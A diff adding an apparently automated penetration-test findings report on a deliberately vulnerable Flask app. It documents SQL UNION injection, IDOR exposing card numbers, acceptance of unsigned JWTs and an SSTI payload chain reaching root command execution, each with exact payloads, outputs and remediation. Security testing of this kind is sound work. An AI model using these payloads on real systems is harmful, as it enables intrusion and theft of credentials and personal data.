@@ -1,0 +1,629 @@
+{
+  "findings": [
+    {
+      "id": "D01",
+      "title": "SQL injection in /search dumps arbitrary SQL results, including admin's plaintext password",
+      "cwe": "CWE-89",
+      "severity": "critical",
+      "entry_point": "POST /search",
+      "evidence_probe_ids": [
+        "R19",
+        "R33"
+      ],
+      "scale": "",
+      "chained_from": [],
+      "reproduction": "1) Log in: POST /login {\"username\":\"admin\",\"password\":\"admin123\"} → a JWT is returned in the response header `Authorization` (R02/R06).\n2) Control: POST /search with header `Authorization: <valid token>`, body {\"search\":\"gwagner\"} → returns [\"Shaun\",\"Sawyer\",\"gwagner\"] only (R19).\n3) Exploit: POST /search, same valid token, body {\"search\":\"gwagner' UNION SELECT username, password, 3 FROM user--\"} → response contains both the legit row and [\"admin\",\"admin123\",3], i.e. the concatenated query `SELECT first_name,last_name,username FROM customer WHERE username = '<input>'` executes the injected UNION and returns rows from the `user` table (R33).\nThe same UNION shape can be used to read the whole customer table including cc_num instead of the two-column/3-literal variant.",
+      "remediation": "Use parameterised queries (`db.engine.execute(sqlalchemy.text('... WHERE username = :u'), u=search_term)`) or the ORM filter, never string formatting; add least-privilege DB grants so the app user cannot read the `user` table from a query path that only needs `customer`.",
+      "confidence": 0.97,
+      "evidence_quote": "\"admin123\"",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "",
+      "reproduced": null,
+      "quote_specific": true,
+      "counterevidence": "The /search path does require a valid JWT: an unauthenticated POST returns 403 'Not Authenticated!' (R47), and the boolean-differential oracle (sql_boolean, R20-R32) came back not_confirmed because the response shape for TRUE/FALSE variants does not differ. Neither limits the finding: a legitimate token is a normal precondition for this route and the UNION-based extraction succeeded outright with real data returned in the response body.",
+      "poe_level": 3,
+      "poe_rationale": "The injected query returned real secret data: the admin account's password value from the `user` table, proving full extraction of out-of-scope rows, not just a boolean/structural difference.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D02",
+      "title": "IDOR: any token holder can read every customer's record (incl. credit-card numbers) by walking /get/<cust_id> 1..5",
+      "cwe": "CWE-639",
+      "severity": "high",
+      "entry_point": "GET /get/<cust_id>",
+      "evidence_probe_ids": [
+        "R03",
+        "R04",
+        "R07",
+        "R08",
+        "R09",
+        "R10"
+      ],
+      "scale": "5 of 5 customer records (ids 1-5) were readable with a single token, each with a distinct credit-card number",
+      "chained_from": [],
+      "reproduction": "1) GET /get/1 with no Authorization header → 403 {\"Error\":\"Not Authenticated!\"} (R03), the control showing a token is required.\n2) Send a well-formed JWT (see D03) in header `Authorization`. GET /get/1 → 200 with Nathan Young's record incl. cc_num 6011759770900640 (R04).\n3) Repeat for /get/2, /get/3, /get/4, /get/5 with the SAME token → 200 with each of those customers' firstname/lastname/email/username and cc_num (R07, R09, R10, R08).\nNo relationship exists between the token's subject and the requested cust_id; the id is taken straight from the URL path and used in `Customer.query.get(cust_id)`.",
+      "remediation": "Derive the customer id from the authenticated token (or check that the token subject owns the requested record) instead of trusting the path parameter; return 403/404 when the caller is not the owner. Also stop returning the full PAN — mask it to the last 4 digits.",
+      "confidence": 0.95,
+      "evidence_quote": "\"cc_num\": \"6011759770900640\"",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "",
+      "reproduced": true,
+      "quote_specific": true,
+      "counterevidence": "An Authorization header is required (R03 returns 403 without one) and the id must exist (a non-existent id returns 404), so this is not an unauthenticated dump. But the app performs no ownership/subject check at all on the path id, so the preconditions are trivially met by any account that can log in.",
+      "poe_level": 3,
+      "poe_rationale": "Five distinct customers' private records including clear-text credit-card numbers were read back, confirmed by the sequential_idor oracle (R34-R43).",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D03",
+      "title": "JWT signature is not verified on /get/<cust_id>: an unsigned/garbage-signature token is accepted",
+      "cwe": "CWE-347",
+      "severity": "medium",
+      "entry_point": "GET /get/<cust_id>",
+      "evidence_probe_ids": [
+        "R03",
+        "R04",
+        "R08"
+      ],
+      "scale": "",
+      "chained_from": [],
+      "reproduction": "1) Control: GET /get/1 with no Authorization header → 403 {\"Error\":\"Not Authenticated!\"} (R03).\n2) Send header `Authorization: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiYWRtaW4ifQ.` (header/payload base64url with a completely EMPTY signature, and without the exp/iss claims the app issues) and GET /get/1 → 200 with customer 1's full record (R04); GET /get/5 with the same token → 200 with customer 5's record (R08).\nBecause the signature segment is empty, the token cannot have been signed with the app's HS256 key, yet it is honoured: the code path calls jwt.decode(token, verify=False) (`insecure_verify`) which returns True unconditionally.",
+      "remediation": "Delete the `insecure_verify`/`jwt.decode(..., verify=False)` path and use the same verified decode (signature + `iss` + `exp`) as /fetch/customer and /search on every route that reads data; treat a missing signature as a hard failure.",
+      "confidence": 0.75,
+      "evidence_quote": "\"cc_num\": \"4188137348925\"",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "",
+      "reproduced": true,
+      "quote_specific": true,
+      "counterevidence": "The jwt_signature_not_verified oracle replay returned not_confirmed (it reported status 500 for its own forged token, R44-R45), so the check is not oracle-confirmed. The direct probe is still a real comparison: no header → 403, unsigned token → 200 with data. Requirements on the payload (well-formed JWT with a JSON payload) are a narrow technical precondition, not an authorization control.",
+      "poe_level": 2,
+      "poe_rationale": "A forged, signature-less token was accepted and used to read records — an authentication-check bypass demonstrated with real data returned — but the data itself is already counted under the IDOR finding.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D04",
+      "title": "SSTI in the 404 error handler: the request URL is rendered with render_template_string, giving config disclosure and OS command execution",
+      "cwe": "CWE-1336",
+      "severity": "critical",
+      "entry_point": "GET /<path> (404 handler)",
+      "evidence_probe_ids": [
+        "R11",
+        "R12",
+        "R13",
+        "R51"
+      ],
+      "scale": "",
+      "chained_from": [],
+      "reproduction": "1) GET /{{7*7}} → 404 page whose body contains `http://target:5050/49` (R11); the literal 49 shows the path segment is evaluated by Jinja before being written into the error template. Control: GET /nonexistentpage{{7*191}} → body shows `nonexistentpage1337` and the same static text (R12); a plain 404 for a route with no template characters renders the path unchanged — so the evaluation is template evaluation, not simple string handling (also confirmed by the template_injection oracle, R14-R17).\n2) GET /{{config}} → the 404 body returns the full Flask config mapping (JSON_AS_ASCII etc.) (R13).\n3) GET /{{config.SECRET_KEY_HMAC}} → body renders `http://target:5050/secret`, disclosing the JWT signing key (R46).\n4) GET /{{config.__class__.__init__.__globals__[\"o\"+\"s\"].popen(\"id\").read()}} → 404 body renders `http://target:5050/uid=0(root) gid=0(root) groups=0(root)` (R51) — arbitrary command execution as root. (Note concatenating 'o'+'s' was needed; the plain `cycler.__init__.__globals__.os...` and `lipsum.__globals__[\"os\"]` variants returned 500, R48/R50.)",
+      "remediation": "Never pass the request URL (or any request-derived string) into render_template_string. Render a static template and insert the path via escaped interpolation (`{{ path }}` with autoescaping) or use `render_template('404.html', path=request.path)`; treat the error page as data-only output.",
+      "confidence": 0.96,
+      "evidence_quote": "uid=0(root) gid=0(root) groups=0(root)",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "",
+      "reproduced": true,
+      "quote_specific": true,
+      "counterevidence": "The sink is reached only on the 404 path (unknown URLs), and the app's own Jinja sandbox is what limits nothing here — there is no sandbox, no allow-list and no escaping of the URL before render_template_string, so every unknown path is an execution vector. Some deeper payloads (cycler/lipsum with '.' in the attribute) returned 500 (R48, R50), which only shows those particular attribute chains were blocked by name, not that a control exists — a working chain was found (R51).",
+      "poe_level": 4,
+      "poe_rationale": "A crafted URL executed an OS command and returned its output (id → uid=0(root)) and also disclosed the Flask secret key, i.e. full server-side code execution, not merely expression evaluation.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D05",
+      "title": "/fetch/customer returns any customer id passed in the body instead of the caller's own record",
+      "cwe": "CWE-639",
+      "severity": "medium",
+      "entry_point": "POST /fetch/customer",
+      "evidence_probe_ids": [
+        "R18",
+        "R49"
+      ],
+      "scale": "",
+      "chained_from": [],
+      "reproduction": "1) Log in via POST /login to obtain a valid Authorization token (R02/R06).\n2) POST /fetch/customer with that token and body {\"id\":1} → customer 1's record with cc_num 6011759770900640 (R18).\n3) Same token, body {\"id\":3} → 200 with customer 3's record (Monica Gray, cc_num 3337073732822189) (R49).\nThe route is documented/intended to return the caller's own customer record, but it binds the raw body field `id` into `Customer.query.get(customer_id)` with no check that the authenticated user owns that row.",
+      "remediation": "Ignore any client-supplied id here and resolve the record from the authenticated identity (token subject → user → customer). If an id must be accepted, enforce an ownership check and return 403 for other customers' rows.",
+      "confidence": 0.8,
+      "evidence_quote": "\"cc_num\": \"3337073732822189\"",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "",
+      "reproduced": null,
+      "quote_specific": true,
+      "counterevidence": "A valid signature-checked JWT is required on this route (verify_jwt with the real HMAC key), and only the `admin` account can log in for real, which narrows who can abuse it in this deployment. No ownership or role check exists once past the token check; the id in the body is fully attacker-controlled and was shown to change which row is returned (R18 vs R49).",
+      "poe_level": 3,
+      "poe_rationale": "Another customer's full record, including credit-card number, was returned to a caller requesting a different id — real sensitive data read across an ownership boundary.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "O01",
+      "title": "sequential idor confirmed by oracle at /get/1",
+      "cwe": "CWE-639",
+      "severity": "high",
+      "entry_point": "/get/1",
+      "evidence_probe_ids": [
+        "R34",
+        "R35",
+        "R36",
+        "R37",
+        "R38",
+        "R39",
+        "R40",
+        "R41",
+        "R42",
+        "R43"
+      ],
+      "scale": "",
+      "chained_from": [],
+      "reproduction": "the same session read 5 of 5 ids with pairwise-distinct 2xx content that an anonymous request does not get: one account can read other accounts' private records",
+      "remediation": "",
+      "confidence": 1.0,
+      "evidence_quote": "",
+      "quote_verified": null,
+      "status": "exploited",
+      "oracle": "sequential_idor",
+      "reproduced": null,
+      "quote_specific": null,
+      "counterevidence": "",
+      "poe_level": 0,
+      "poe_rationale": "",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    }
+  ],
+  "static_findings": [
+    {
+      "id": "S01",
+      "kind": "hardcoded_secret",
+      "cwe": "CWE-798",
+      "file": "app/app.py",
+      "line": 28,
+      "title": "Hard-coded framework secret key",
+      "detail": "secret_key is assigned a string literal in source; the signing key is fixed and shared across every deployment instead of read from the environment."
+    },
+    {
+      "id": "S02",
+      "kind": "no_auth_throttle",
+      "cwe": "CWE-307",
+      "file": "app/app.py",
+      "line": 135,
+      "title": "Login route with no brute-force throttling",
+      "detail": "route reg_customer authenticates a user but applies no rate limit, lockout or attempt counter, so credentials can be guessed at full request speed."
+    },
+    {
+      "id": "S03",
+      "kind": "weak_password_hash",
+      "cwe": "CWE-327",
+      "file": "app/app.py",
+      "line": 141,
+      "title": "Password hashed with MD5",
+      "detail": "hashlib.md5() hashes a password-derived value in route reg_customer; MD5 is fast and unsalted, so captured digests fall to an offline dictionary attack."
+    },
+    {
+      "id": "S04",
+      "kind": "no_auth_throttle",
+      "cwe": "CWE-307",
+      "file": "app/app.py",
+      "line": 151,
+      "title": "Login route with no brute-force throttling",
+      "detail": "route reg_user authenticates a user but applies no rate limit, lockout or attempt counter, so credentials can be guessed at full request speed."
+    },
+    {
+      "id": "S05",
+      "kind": "no_auth_throttle",
+      "cwe": "CWE-307",
+      "file": "app/app.py",
+      "line": 171,
+      "title": "Login route with no brute-force throttling",
+      "detail": "route login authenticates a user but applies no rate limit, lockout or attempt counter, so credentials can be guessed at full request speed."
+    }
+  ],
+  "secure_entry_points": [
+    "GET / (index/help page rendered normally, no injection or data exposure - R01)",
+    "POST /login with valid seeded credentials (returns JWT in Authorization header, no verbose errors - R02, R06)",
+    "POST /search without an Authorization header (correctly rejected 403 'Not Authenticated!' - R47)"
+  ],
+  "not_probed": [
+    "POST /xxe_uploader: no multipart XML upload was sent - XXE (file disclosure / SSRF) untested",
+    "POST /yaml_hammer: no YAML file was uploaded, so yaml.load deserialization RCE was not exercised",
+    "POST /register/user: never called - account creation, admin creation and mass assignment untested",
+    "POST /login: no SQL-injection or username-enumeration payloads were sent to the credential query",
+    "GET / + OPTIONS/PUT/DELETE on known routes: no HTTP method matrix was run, so method-based auth gaps are unverified",
+    "Wordlist/nested-path enumeration: not performed - discovered routes came from the source file only"
+  ],
+  "coverage": [
+    {
+      "entry_point": "GET /get/<cust_id>",
+      "risk_area": "IDOR via sequential customer id",
+      "outcome": "needs_follow_up",
+      "evidence": "demoted from no_issue_found: contradicts confirmed finding D02, which cites the same evidence (was: sequential_idor oracle confirmed 5 of 5 ids readable with distinct content; reported as finding D02 (unauth control R03 returns 403).)",
+      "evidence_probe_ids": [
+        "R03",
+        "R34",
+        "R35",
+        "R36",
+        "R37",
+        "R38",
+        "R39",
+        "R40",
+        "R41",
+        "R42",
+        "R43"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "GET /<path> (404 handler)",
+      "risk_area": "SSTI reflected from request.url into render_template_string",
+      "outcome": "needs_follow_up",
+      "evidence": "demoted from no_issue_found: contradicts confirmed finding D04, which cites the same evidence (was: template_injection oracle confirmed: '{{7*7}}' came back as 49 and its control '{{7*191}}' did not; reported as finding D04.)",
+      "evidence_probe_ids": [
+        "R11",
+        "R14",
+        "R15",
+        "R16",
+        "R17"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /search",
+      "risk_area": "SQL injection in the search parameter",
+      "outcome": "needs_follow_up",
+      "evidence": "demoted from no_issue_found: contradicts confirmed finding D01, which cites the same evidence (was: UNION SELECT injection returned rows from the user table; reported as finding D01.)",
+      "evidence_probe_ids": [
+        "R19",
+        "R33"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /login",
+      "risk_area": "SQL injection / auth bypass in credentials",
+      "outcome": "needs_follow_up",
+      "evidence": "Login was only exercised with the valid seeded credentials (R02, R06). No injection payloads (' OR 1=1--, username enumeration) were sent to /login before the budget ran out, so credential handling is untested.",
+      "evidence_probe_ids": [],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /register/user",
+      "risk_area": "mass assignment / privilege via registration (extra role or id fields, admin creation)",
+      "outcome": "needs_follow_up",
+      "evidence": "The route was identified in source (creates a User with username/password) but no registration request was ever sent, so neither account creation nor field binding was verified.",
+      "evidence_probe_ids": [],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /xxe_uploader",
+      "risk_area": "XXE via uploaded document",
+      "outcome": "needs_follow_up",
+      "evidence": "Only GET /xxe (R52) and GET /yaml (R54) were fetched to confirm the upload forms exist; no multipart upload carrying an external-entity payload was sent, and the xxe/path_traversal_known_file oracles were not run.",
+      "evidence_probe_ids": [],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /yaml_hammer",
+      "risk_area": "insecure deserialization via yaml.load",
+      "outcome": "needs_follow_up",
+      "evidence": "Source shows yaml.load on the uploaded file (app.py:329) but no upload was sent, so no deserialization payload was tested (the insecure_deserialization oracle was not invoked).",
+      "evidence_probe_ids": [],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "GET / (index)",
+      "risk_area": "information disclosure of route map / help text",
+      "outcome": "no_issue_found",
+      "evidence": "Index renders 'You have reached the Vulnerable App.' plus a help listing; it discloses only the documented route names, no credentials, secrets or stack traces.",
+      "evidence_probe_ids": [
+        "R01"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "target root",
+      "risk_area": "route_discovery (exhaustive endpoint enumeration)",
+      "outcome": "needs_follow_up",
+      "evidence": "No wordlist run, no nested-path sweep and no HTTP method matrix were executed; only the documented routes plus a handful of guessed paths (/reply, /nonexistentpage...) were requested (R53, R12). The route space is therefore NOT exhaustively explored and a discovery_artifact cannot honestly be claimed.",
+      "evidence_probe_ids": [],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "GET /get/<cust_id>",
+      "risk_area": "JWT signature verification",
+      "outcome": "needs_follow_up",
+      "evidence": "demoted from ruled_out: contradicts confirmed finding D02, which cites the same evidence (was: No — this risk was NOT ruled out; the jwt_signature_not_verified oracle replay came back not_confirmed (500 on its forged token, R44/R45), yet the direct probe shows an empty-signature token accepted (R04, R08 vs the 403 control R03). Filed as finding D03; recorded here only to note that the oracle check itself was inconclusive.)",
+      "evidence_probe_ids": [
+        "R03",
+        "R04",
+        "R44",
+        "R45"
+      ],
+      "discovery_artifact": null
+    }
+  ],
+  "replay": {
+    "reproduced": 3,
+    "not_reproduced": 0,
+    "not_replayable": 2
+  },
+  "specificity": {
+    "specific": 5,
+    "non_discriminating": 0,
+    "not_checked": 0
+  },
+  "graph": {
+    "assets": [
+      {
+        "id": "asset:identity:admin",
+        "kind": "identity",
+        "label": "admin"
+      }
+    ],
+    "nodes": [
+      {
+        "id": "O01",
+        "kind": "fact",
+        "label": "template_expression_evaluated: '{{402*317}}' came back as 127434 and its control '{{402x317}}' did not: the value is evaluated by a template engine",
+        "requests": [
+          "R14",
+          "R15",
+          "R16",
+          "R17"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O02",
+        "kind": "intent",
+        "label": "boolean_differential: no TRUE/FALSE pair separated from each other against the baseline",
+        "requests": [
+          "R20",
+          "R21",
+          "R22",
+          "R23",
+          "R24",
+          "R25",
+          "R26",
+          "R27",
+          "R28",
+          "R29",
+          "R30",
+          "R31",
+          "R32"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O03",
+        "kind": "fact",
+        "label": "sequential_idor: the same session read 5 of 5 ids with pairwise-distinct 2xx content that an anonymous request does not get: one account can read other accounts' private records",
+        "requests": [
+          "R34",
+          "R35",
+          "R36",
+          "R37",
+          "R38",
+          "R39",
+          "R40",
+          "R41",
+          "R42",
+          "R43"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O04",
+        "kind": "intent",
+        "label": "jwt_forged_token_accepted: the real token was not accepted at this endpoint (status 500)",
+        "requests": [
+          "R44",
+          "R45"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C01",
+        "kind": "intent",
+        "label": "IDOR via sequential customer id @ GET /get/<cust_id>: needs_follow_up",
+        "requests": [
+          "R03",
+          "R34",
+          "R35",
+          "R36",
+          "R37",
+          "R38",
+          "R39",
+          "R40",
+          "R41",
+          "R42",
+          "R43"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C02",
+        "kind": "intent",
+        "label": "SSTI reflected from request.url into render_template_string @ GET /<path> (404 handler): needs_follow_up",
+        "requests": [
+          "R11",
+          "R14",
+          "R15",
+          "R16",
+          "R17"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C03",
+        "kind": "intent",
+        "label": "SQL injection in the search parameter @ POST /search: needs_follow_up",
+        "requests": [
+          "R19",
+          "R33"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C04",
+        "kind": "intent",
+        "label": "SQL injection / auth bypass in credentials @ POST /login: needs_follow_up",
+        "requests": [],
+        "derived_from": []
+      },
+      {
+        "id": "C05",
+        "kind": "intent",
+        "label": "mass assignment / privilege via registration (extra role or id fields, admin creation) @ POST /register/user: needs_follow_up",
+        "requests": [],
+        "derived_from": []
+      },
+      {
+        "id": "C06",
+        "kind": "intent",
+        "label": "XXE via uploaded document @ POST /xxe_uploader: needs_follow_up",
+        "requests": [],
+        "derived_from": []
+      },
+      {
+        "id": "C07",
+        "kind": "intent",
+        "label": "insecure deserialization via yaml.load @ POST /yaml_hammer: needs_follow_up",
+        "requests": [],
+        "derived_from": []
+      },
+      {
+        "id": "C08",
+        "kind": "intent",
+        "label": "information disclosure of route map / help text @ GET / (index): no_issue_found",
+        "requests": [
+          "R01"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C09",
+        "kind": "intent",
+        "label": "route_discovery (exhaustive endpoint enumeration) @ target root: needs_follow_up",
+        "requests": [],
+        "derived_from": []
+      },
+      {
+        "id": "C10",
+        "kind": "intent",
+        "label": "JWT signature verification @ GET /get/<cust_id>: needs_follow_up",
+        "requests": [
+          "R03",
+          "R04",
+          "R44",
+          "R45"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "F01",
+        "kind": "finding",
+        "label": "SQL injection in /search dumps arbitrary SQL results, including admin's plaintext password (CWE-89)",
+        "requests": [
+          "R19",
+          "R33"
+        ],
+        "derived_from": [
+          "C03"
+        ]
+      },
+      {
+        "id": "F02",
+        "kind": "finding",
+        "label": "IDOR: any token holder can read every customer's record (incl. credit-card numbers) by walking /get/<cust_id> 1..5 (CWE-639)",
+        "requests": [
+          "R03",
+          "R04",
+          "R07",
+          "R08",
+          "R09",
+          "R10"
+        ],
+        "derived_from": [
+          "C01",
+          "C10"
+        ]
+      },
+      {
+        "id": "F03",
+        "kind": "finding",
+        "label": "JWT signature is not verified on /get/<cust_id>: an unsigned/garbage-signature token is accepted (CWE-347)",
+        "requests": [
+          "R03",
+          "R04",
+          "R08"
+        ],
+        "derived_from": [
+          "C01",
+          "C10"
+        ]
+      },
+      {
+        "id": "F04",
+        "kind": "finding",
+        "label": "SSTI in the 404 error handler: the request URL is rendered with render_template_string, giving config disclosure and OS command execution (CWE-1336)",
+        "requests": [
+          "R11",
+          "R12",
+          "R13",
+          "R51"
+        ],
+        "derived_from": [
+          "C02"
+        ]
+      },
+      {
+        "id": "F05",
+        "kind": "finding",
+        "label": "/fetch/customer returns any customer id passed in the body instead of the caller's own record (CWE-639)",
+        "requests": [
+          "R18",
+          "R49"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "F06",
+        "kind": "finding",
+        "label": "sequential idor confirmed by oracle at /get/1 (CWE-639)",
+        "requests": [
+          "R34",
+          "R35",
+          "R36",
+          "R37",
+          "R38",
+          "R39",
+          "R40",
+          "R41",
+          "R42",
+          "R43"
+        ],
+        "derived_from": [
+          "O03"
+        ]
+      }
+    ],
+    "anchors": []
+  },
+  "retest": {},
+  "todolist": [],
+  "planner_pushbacks": [],
+  "capabilities": []
+}
